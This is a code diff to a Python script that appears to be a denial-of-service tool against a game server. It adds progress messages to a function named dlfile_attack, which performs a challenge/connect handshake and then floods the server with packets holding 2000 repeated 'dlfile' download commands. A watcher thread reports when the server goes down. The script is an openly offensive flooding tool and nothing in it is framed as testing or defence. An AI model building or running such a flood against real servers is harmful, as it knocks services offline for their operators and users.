@@ -88,15 +88,22 @@ def build_attack_packet(sequence, qport, cookie, dlfile_cmds, use_cookie=True):
     return b"".join(parts)
 
 def dlfile_attack(ip, port, duration):
+    print(f"[*] getting challenge...")
     challenge = get_challenge(ip, port)
     if challenge is None:
+        print(f"[-] challenge failed")
         return
+    print(f"[+] challenge: {challenge}")
+
+    print(f"[*] connecting...")
     protinfo = connect(ip, port, challenge)
     if not protinfo:
+        print(f"[-] connect failed")
         return
 
     cookie = int(protinfo.get("cookie", "0"), 16) if "cookie" in protinfo else 0
     use_cookie = cookie != 0
+    print(f"[+] connected, cookie: {cookie}, use_cookie: {use_cookie}")
 
     resource = "models/player.mdl"
     attack_cmds = [f"dlfile {resource}"] * 2000
@@ -124,10 +131,12 @@ def dlfile_attack(ip, port, duration):
     def watcher():
         while not stop.is_set():
             if q(ip, port, 1.0) is None:
+                print(f"[!] server down")
                 stop.set()
                 break
             time.sleep(1)
 
+    print(f"[+] dlfile attack started for {duration}s")
     t = time.time()
     threading.Thread(target=sender, daemon=True).start()
     threading.Thread(target=watcher, daemon=True).start()
@@ -139,6 +148,7 @@ def dlfile_attack(ip, port, duration):
     stop.set()
     time.sleep(0.3)
     s.close()
+    print(f"[+] done, sent {sent} attack packets")
 
 os.system('cls' if os.name=='nt' else 'clear')
 print(G + r"""
